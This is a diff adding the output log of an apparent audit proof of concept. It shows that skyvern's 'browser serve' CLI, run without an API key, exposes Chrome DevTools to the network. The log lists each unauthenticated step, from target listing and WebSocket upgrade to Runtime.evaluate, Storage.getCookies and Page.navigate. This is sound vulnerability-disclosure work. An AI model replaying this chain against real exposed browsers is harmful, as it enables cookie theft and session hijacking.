@@ -1,0 +1,22 @@
+# Real CLI proof — SKY-CDP-01
+# 2026-12-13, audit host Linux 6.14.0-37-generic x86_64
+# victim: skyvern 1.0.58 CLI, `skyvern browser serve --headless --port 9555 --chrome-path /snap/bin/chromium` with no --api-key
+# chrome: Chromium 158.0.8127.88 (snap), CDP bound to 127.0.0.1:10555
+# proxy:  0.0.0.0:9555 (see the ss output at the end)
+# client: .venv/bin/python pocs/real_cli_probe.py 192.168.1.106 9555
+#        the client runs on the same host and uses its LAN address; not a second machine.
+#        the cookie is a test value from the script own origin; no profile data was read.
+
+PASS 1: GET /json/version -> 200 'Chrome/158.0.8127.88', no x-api-key
+PASS 2: GET /json/list -> 200, 2 target(s), no x-api-key
+        attacker gets: ws://192.168.1.106:9555/devtools/page/B2D3DD3C5395906588B142D90683A4CD
+PASS 3: /devtools WebSocket upgraded with no credential
+PASS 4: Runtime.evaluate ran in the page (title='before')
+PASS 5: Storage.getCookies returned the test cookie (1 cookie(s) in the jar)
+PASS 6: Page.navigate changed the page (title='after')
+RESULT: 0 failure(s)
+REAL CLI PROOF: a network peer read cookies and drove the served Chrome with no credential
+
+# Listening sockets while the CLI ran:
+LISTEN 0      128          0.0.0.0:9555       0.0.0.0:*          
+LISTEN 0      10         127.0.0.1:10555      0.0.0.0:*          
